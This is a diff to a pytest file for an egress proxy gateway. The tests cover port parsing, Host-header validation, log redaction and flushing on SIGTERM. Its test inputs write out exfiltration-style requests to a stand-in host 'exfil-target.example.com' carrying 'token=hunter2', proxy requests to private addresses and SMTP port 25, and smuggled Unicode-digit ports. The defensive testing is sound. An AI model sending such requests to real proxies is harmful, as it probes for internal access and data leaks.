@@ -36,6 +36,14 @@ def test_split_host_port():
         G.split_host_port("x:y", 80)
 
 
+@pytest.mark.parametrize("port", ["\u0664\u0664\u0663", "\uff14\uff14\uff13", "\u096a\u096a\u0969", "+443",
+                                  "0x1bb", " 443"])
+def test_ports_are_ascii_digits_only(port):
+    with pytest.raises(G.Denied):
+        G.split_host_port(f"example.com:{port}", 80)
+    assert G.N.split_authority(f"example.com:{port}", 443) is None
+
+
 def test_rewrite_absolute_strips_hop_headers():
     host, port, head, mism = G.rewrite_absolute(
         "GET", "http://user@example.com:8080/a?b=1", "HTTP/1.1",
@@ -86,7 +94,7 @@ async def test_proxy_denies_private_destinations(monkeypatch):
     async with server:
         data = await _request(port, b"CONNECT 127.0.0.1:443 HTTP/1.1\r\n\r\n")
         assert data.startswith(b"HTTP/1.1 403")
-        data = await _request(port, b"GET http://192.168.1.1/ HTTP/1.1\r\nHost: x\r\n\r\n")
+        data = await _request(port, b"GET http://192.168.1.1/ HTTP/1.1\r\nHost: 192.168.1.1\r\n\r\n")
         assert data.startswith(b"HTTP/1.1 403")
         data = await _request(port, b"CONNECT example.com:25 HTTP/1.1\r\n\r\n")
         assert data.startswith(b"HTTP/1.1 403")
@@ -171,9 +179,12 @@ async def test_serve_listens_on_the_control_port_and_stops_on_sigterm():
 TOKEN = "bdhgw1_" + "t" * 43
 
 
+MAC = "02:11:22:33:44:55"
+
+
 class Ifaces:
     def of(self, ip):
-        return ("lo", 1)
+        return ("lo", 1, MAC)
 
 
 async def _serve(gw, handler):
@@ -182,7 +193,7 @@ async def _serve(gw, handler):
 
 
 def _rows(gw):
-    rows, _ = gw.rec.take()
+    rows, _, _ = gw.rec.take()
     return rows
 
 
@@ -277,7 +288,7 @@ async def _ctl(gw, method, path, body=None, token=TOKEN):
     return int(head.split()[1]), json.loads(rest or b"{}")
 
 
-ENTRY = {"app": "weather", "install": "0123456789abcdef", "version": "1.0.0", "digest": ""}
+ENTRY = {"app": "weather", "install": "0123456789abcdef", "version": "1.0.0", "digest": "", "mac": MAC}
 
 
 async def test_the_control_port_needs_the_bearer():
@@ -324,3 +335,128 @@ async def test_reports_reach_the_broker_with_the_token():
     assert head.startswith("POST /_broker/rpc/gateway.egress_report HTTP/1.1")
     assert f"Authorization: Bearer {TOKEN}" in head
     assert env["rev"] == "r9" and env["rows"][0]["host"] == "example.com" and "stats" in env
+
+
+# -- what the proxy logs (never names or request text) ---------------------------------
+
+SECRET_HOST = "exfil-target.example.com"
+
+
+@pytest.mark.parametrize("payload", [
+    f"CONNECT {SECRET_HOST}:25 HTTP/1.1\r\n\r\n".encode(),
+    f"GET http://{SECRET_HOST}/q?token=hunter2 HTTP/1.1\r\nHost: {SECRET_HOST}\r\n\r\n".encode(),
+    f"GET http://{SECRET_HOST}/q?token=hunter2 HTTP/1.1\r\nHost: bad host!\r\n\r\n".encode(),
+    f"CONNECT {SECRET_HOST}:443?token=hunter2 HTTP/1.1\r\n\r\n".encode(),
+    f"BREW {SECRET_HOST} token=hunter2\r\n\r\n".encode(),
+])
+async def test_logs_carry_no_destination_or_request_text(monkeypatch, caplog, payload):
+    async def unresolved(host, port, allowed):
+        raise G.Denied(502, f"cannot resolve {host}", "unresolved")
+    monkeypatch.setattr(G, "proxy_allowed_from", lambda local, prefix: True)
+    monkeypatch.setattr(G, "open_vetted", unresolved)
+    caplog.set_level("DEBUG", logger=G.log.name)
+    caplog.set_level("DEBUG", logger=G.E.log.name)
+    gw = G.Gateway("127.0.0.1:1", "10.213", [80, 443])
+    server, port = await _serve(gw, gw.proxy)
+    async with server:
+        data = await _request(port, payload)
+    assert data.startswith(b"HTTP/1.1 4") or data.startswith(b"HTTP/1.1 5")
+    text = caplog.text
+    assert caplog.records and "exfil" not in text and "hunter2" not in text and "token" not in text
+
+
+async def test_a_malformed_host_header_is_a_bounded_400(monkeypatch):
+    monkeypatch.setattr(G, "proxy_allowed_from", lambda local, prefix: True)
+
+    async def never(*a):
+        raise AssertionError("a request with a bad Host was forwarded")
+    monkeypatch.setattr(G, "open_vetted", never)
+    gw = G.Gateway("127.0.0.1:1", "10.213", [80, 443])
+    server, port = await _serve(gw, gw.proxy)
+    bad_hosts = [b"bad host!", b"example.com:\xd9\xa8\xd9\xa0", b"x" * 3000, b"[::1", b"a..b", b""]
+    async with server:
+        for bad in bad_hosts:
+            data = await _request(port, b"GET http://example.com/ HTTP/1.1\r\nHost: " + bad + b"\r\n\r\n")
+            assert data.startswith(b"HTTP/1.1 400"), bad
+            assert len(data) < 256 and bad not in data.split(b"\r\n\r\n", 1)[1] or not bad
+    rows = _rows(gw)
+    assert {r["outcome"] for r in rows} == {"bad_request"} and {r["host"] for r in rows} == {N_INVALID}
+
+
+N_INVALID = G.N.INVALID
+
+
+async def test_rewrite_absolute_refuses_a_bad_host():
+    for bad in ("bad host!", "example.com:\u0668\u0660", "a..b"):
+        with pytest.raises(G.Denied) as info:
+            G.rewrite_absolute("GET", "http://example.com/", "HTTP/1.1", [f"Host: {bad}"])
+        assert info.value.status == 400
+
+
+# -- stopping flushes what the gateway holds -------------------------------------------
+
+async def test_sigterm_with_an_open_tunnel_flushes_the_pending_rows(monkeypatch):
+    """A swap stops the old gateway with SIGTERM: its live tunnels are ended,
+    their counts land in the table, and the last seal reaches the hub."""
+    import os
+    import signal
+
+    from .test_egress import handshake, records, sni_ext
+
+    got = []
+
+    async def broker(reader, writer):
+        head = await reader.readuntil(b"\r\n\r\n")
+        length = int([h for h in head.decode().split("\r\n") if h.lower().startswith("content-length")][0]
+                     .split(":")[1])
+        got.append(json.loads(await reader.readexactly(length)))
+        writer.write(b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\n{}")
+        await writer.drain()
+        writer.close()
+
+    async def upstream(reader, writer):
+        await reader.read(4096)
+        writer.write(b"y" * 100)
+        await writer.drain()
+        await asyncio.sleep(30)            # a long-lived tunnel
+    bsrv, bport = await _serve(None, broker)
+    usrv, uport = await _serve(None, upstream)
+
+    async def vetted(host, port, allowed):
+        r, w = await asyncio.open_connection("127.0.0.1", uport)
+        return r, w, "203.0.113.9"
+    monkeypatch.setattr(G, "proxy_allowed_from", lambda local, prefix: True)
+    monkeypatch.setattr(G, "open_vetted", vetted)
+    gw = G.Gateway(f"127.0.0.1:{bport}", "10.213", [443], control_net="127.0.0.0/8", token=TOKEN)
+    gw.rec.event(("weather", "0123456789abcdef", "1.0.0", ""), "connect", "pending.example.com", "", 443,
+                 "unresolved")
+    socks = [socket.socket() for _ in range(3)]
+    for s_ in socks:
+        s_.bind(("127.0.0.1", 0))
+    ports = [s_.getsockname()[1] for s_ in socks]
+    for s_ in socks:
+        s_.close()
+    async with bsrv, usrv:
+        task = asyncio.create_task(G.serve(ports[0], ports[1], gw, ports[2]))
+        for _ in range(100):
+            try:
+                reader, writer = await asyncio.open_connection("127.0.0.1", ports[1])
+                break
+            except OSError:
+                await asyncio.sleep(0.02)
+        writer.write(b"CONNECT api.example.com:443 HTTP/1.1\r\n\r\n")
+        await reader.readuntil(b"\r\n\r\n")
+        writer.write(records(handshake(sni_ext("api.example.com"))))
+        await writer.drain()
+        assert await reader.readexactly(100) == b"y" * 100
+        started = asyncio.get_running_loop().time()
+        os.kill(os.getpid(), signal.SIGTERM)
+        await asyncio.wait_for(task, 10)
+        took = asyncio.get_running_loop().time() - started
+        writer.close()
+    assert took < G.CLOSE_GRACE + G.FLUSH_BUDGET + 1
+    rows = [r for env in got for r in env["rows"]]
+    hosts = {r["host"]: r for r in rows}
+    assert "pending.example.com" in hosts
+    tunnel = hosts["api.example.com"]
+    assert tunnel["sni"] == "api.example.com" and tunnel["conns"] == 1 and tunnel["down"] == 100
